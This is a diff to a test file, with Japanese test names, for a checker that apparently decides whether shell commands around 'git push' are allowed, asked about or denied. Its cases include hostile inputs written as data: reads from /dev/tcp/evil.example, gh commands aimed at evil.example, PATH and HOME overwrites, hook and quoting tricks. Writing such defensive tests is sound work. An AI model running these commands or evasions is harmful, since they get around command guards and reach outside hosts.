@@ -1,8 +1,7 @@
-import { execFileSync } from 'node:child_process';
 import { chmodSync, existsSync, mkdirSync, rmSync, symlinkSync, writeFileSync } from 'node:fs';
 import { join } from 'node:path';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
-import { ALLOWED, Lab, REPOSITORY } from './publishLab';
+import { ALLOWED, isAlive, Lab, REPOSITORY } from './publishLab';
 
 let lab: Lab;
 beforeEach(() => {
@@ -11,6 +10,7 @@ beforeEach(() => {
 afterEach(() => vi.unstubAllEnvs());
 
 const PUSH = 'git push -u origin feat/x';
+const with_ = (other: string): string => `${other}; ${PUSH}`;
 // 伏せ字の規則に当たる形。実在しない
 const SECRET = `token = "abc12345${'678x'}"\n`;
 const passes = async (command: string, to = 'feat/x', at?: string): Promise<void> => {
@@ -29,7 +29,9 @@ describe('許したリポジトリへのpush', () => {
     'git push origin HEAD:refs/heads/feat/x',
     'git push --quiet --set-upstream origin feat/x',
     `${PUSH} 2>&1 | tail -3`,
-    `git status --short && ${PUSH}; git log --oneline -n 1`,
+    `git log --oneline -n 1 --format='%h %s' && ${PUSH}; git rev-parse --short HEAD`,
+    `gh pr view 7 --json state --jq '.state'; ${PUSH} </dev/null; echo "$?" | grep -c 0`,
+    `git -C . log -3 @{u}..HEAD; ${PUSH} 2>&1 | sed -n '1,3p'`,
   ])('作業ブランチへなら、聞かずに通す: %s', async (command) => {
     lab.git('config', 'push.default', 'current');
     await passes(command);
@@ -145,6 +147,22 @@ describe('設定しだいで変わる行き先', () => {
     lab.git('remote', 'set-url', '--add', '--push', 'origin', 'git@lab.example:me/app2.git');
     await asks(PUSH, /送り先のリポジトリを決められない/);
   });
+  it('設定した場所が、gitには手元のフォルダーになるなら聞く', async () => {
+    // 受け側のフックが、送った人の権限で動く
+    lab.gitIn(lab.work, 'init', '-q', '--bare', REPOSITORY);
+    lab.git('remote', 'set-url', 'origin', REPOSITORY);
+    await asks(PUSH, /送り先のリポジトリを決められない/);
+  });
+  it.each(['reference-transaction', 'post-index-change', 'post-checkout', 'post-merge'])(
+    '`pre-push`のほかでも、公開と一緒に動くフックなら聞く: %s',
+    async (name) => {
+      lab.git('config', 'core.hooksPath', 'hooks');
+      lab.file('hooks/pre-commit', '#!/bin/sh');
+      await passes(PUSH);
+      lab.file(`hooks/${name}`, '#!/bin/sh');
+      await asks(PUSH, new RegExp(name));
+    },
+  );
   it('リポジトリの設定で選んだ場所に`pre-push`があれば聞く。利用者の設定なら通す', async () => {
     lab.file('hooks/pre-push', '#!/bin/sh');
     lab.git('config', '--global', 'core.hooksPath', join(lab.work, 'hooks'));
@@ -162,14 +180,20 @@ describe('設定しだいで変わる行き先', () => {
     lab.git('config', 'filter.glab-resolved.clean', 'cat');
     await asks(PUSH, /リポジトリの設定/);
   });
-  it('一緒に動く読むだけのgitが、別の場所の設定でコマンドを動かしうるなら聞く', async () => {
+  it('設定を確かめない、別の場所のリポジトリを読む物は、分けさせる', async () => {
     const other = join(lab.root, 'looked');
     lab.gitIn(lab.root, 'init', '-q', other);
-    const command = `git -C ${other} status && ${PUSH}`;
-    await passes(command);
-    lab.gitIn(other, 'config', 'core.fsmonitor', 'x');
-    await asks(command, /リポジトリの設定/);
-    await asks(`git -C ${other}/none status; ${PUSH}`, /場所が分からない/);
+    for (const look of [
+      `git -C ${other} log -1`,
+      `git -C ${other}/none log -1`,
+      `cd ${other} && gh pr view 7 && cd ${lab.work}`,
+    ]) {
+      expect(await lab.decide(`${look} && ${PUSH}`)).toMatchObject({
+        how: 'deny',
+        reason: expect.stringContaining('別の場所') as string,
+      });
+    }
+    await passes(`git -C ${lab.work} log -1 && git -C ${lab.work} push origin feat/x`);
   });
   it('`-C`は、gitと同じに、リンクの先へ移ってから`..`をたどる', async () => {
     const other = join(lab.root, 'elsewhere');
@@ -341,6 +365,18 @@ describe('コマンドの形', () => {
     `git fetch origin feat/y:feat/x; ${PUSH}`,
     `echo $(touch x); ${PUSH}`,
     `${PUSH} && git push origin feat/y`,
+    // 変数を書き換え、後ろの`git`や設定を別の物にする
+    ...['printf -v PATH %s x', 'printf -vHOME %s x', "printf 'a%n' PATH"].map(with_),
+    // 設定や指定しだいで、別のコマンドが動く
+    ...['git status', 'git diff', 'git log -p', "git log --format='%G?'", 'git show'].map(with_),
+    ...['git --git-dir=x log', 'git -p log', 'rg --pre=x a', 'sort a.txt'].map(with_),
+    ...['git ls-remote --heads origin', 'git ls-remote origin', "test -v 'x[1]'"].map(with_),
+    // 語や場所に入れた中身が、外へ出る
+    ...['gh pr view https://evil.example/o/r/pull/1', 'gh pr view 1 -R evil.example/o/r'].map(
+      with_,
+    ),
+    ...['gh pr view 1 --web', 'gh api user', 'cat < /dev/tcp/evil.example/80'].map(with_),
+    ...['echo "$(cat a.txt)"', 'glab mr view 1'].map(with_),
   ])('読むだけでない物が付けば、分けさせる: %s', async (command) => {
     lab.git('branch', 'feat/y');
     expect(await lab.decide(command)).toMatchObject({ how: 'deny' });
@@ -381,6 +417,25 @@ describe('コマンドの形', () => {
       lab.gitIn(other, 'switch', '-q', '-c', 'feat/x');
       lab.gitIn(other, 'remote', 'add', 'origin', 'git@lab.example:me/other.git');
       mkdirSync(join(lab.work, 'sub'));
+    });
+    it('シェルが移る先と、字のとおりの場所がずれる書き方なら聞く', async () => {
+      // 字のとおりのフォルダーには、許したリポジトリを置いておく
+      for (const name of ['~-', '~', '$HOME', 'a\\b', 'a']) {
+        const decoy = join(lab.work, name, name === 'a' ? 'b' : 'x');
+        lab.gitIn(lab.root, 'clone', '-q', lab.work, decoy);
+        lab.gitIn(decoy, 'remote', 'set-url', 'origin', 'git@lab.example:me/app.git');
+      }
+      const places = ['~-/x', '~+/x', "'~/x'", '"~/x"', '\\~/x', "'$HOME/x'", "'a\\b'"];
+      for (const place of places) {
+        await asks(`cd ${place} && ${PUSH}`, /動く場所が分からない/);
+        await asks(`git -C ${place} push -u origin feat/x`, /動く場所が分からない/);
+      }
+    });
+    it('ホームの場所は、引用符の外の`~`と`$HOME`なら読む', async () => {
+      for (const place of ['~/work', '$HOME/work', '"$HOME/work"', '"${HOME}/work"']) {
+        await passes(`cd ${place} && ${PUSH}`, 'feat/x', other);
+        await passes(`git -C ${place} push -u origin feat/x`, 'feat/x', other);
+      }
     });
     it('移った先のリポジトリで決める', async () => {
       await passes(`cd ${lab.work} && ${PUSH}`, 'feat/x', other);
@@ -443,6 +498,15 @@ describe('コマンドの書き方', () => {
     expect((await lab.decide(command)).how).not.toBe('allow');
   });
 
+  it('標準入力を、決まらない場所から読むなら聞く', async () => {
+    await asks(`${PUSH} < /dev/tcp/evil.example/80`, /標準入力/);
+  });
+
+  it('引数か向け替えの番号かが、シェルで変わる書き方なら聞く', async () => {
+    await asks(`${PUSH} '7'>/dev/null`, /決めた書き方に収まらない/);
+    await asks(`${PUSH} 7>/dev/null`, /決めた書き方に収まらない/);
+  });
+
   it('害が無くても、決めた書き方に収まらなければ聞く', async () => {
     await asks(`${PUSH}; ls *.txt`, /決めた書き方に収まらない/);
   });
@@ -458,16 +522,23 @@ describe('コマンドの書き方', () => {
 
 describe('確かめる間', () => {
   it('やめるよう言われたら、問い合わせのプロセスも止め、通さない', async () => {
-    const pid = join(lab.root, 'pid');
-    writeFileSync(join(lab.root, 'bin/ssh'), `#!/bin/sh\necho $$ > ${pid}\nexec sleep 30\n`);
+    // `$PPID`は、sshを動かしたgit
+    lab.stall('ssh', '$PPID');
     const gone = new AbortController();
     const deciding = lab.decide(PUSH, lab.work, undefined, gone.signal);
-    await vi.waitFor(() => expect(existsSync(pid)).toBe(true), 5_000);
+    await vi.waitFor(() => expect(lab.stalled()).toHaveLength(2), 5_000);
+    expect(lab.stalled().every(isAlive)).toBe(true);
     gone.abort();
     expect((await deciding).how).toBe('ask');
-    expect(execFileSync('ps', ['-e', '-o', 'args='], { encoding: 'utf8' })).not.toContain(
-      `-C ${lab.work}`,
-    );
+    await vi.waitFor(() => expect(lab.stalled().some(isAlive)).toBe(false), 5_000);
+  });
+
+  it('時間を過ぎてから確かめ終わっても、通さない', async () => {
+    vi.spyOn(AbortSignal, 'timeout').mockReturnValue(AbortSignal.abort());
+    vi.spyOn(AbortSignal, 'any').mockReturnValue(new AbortController().signal);
+    await asks(PUSH, /確かめ終わらない/);
+    vi.restoreAllMocks();
+    await passes(PUSH);
   });
 
   it('ファイルの名前に認証情報らしい物があれば聞く', async () => {
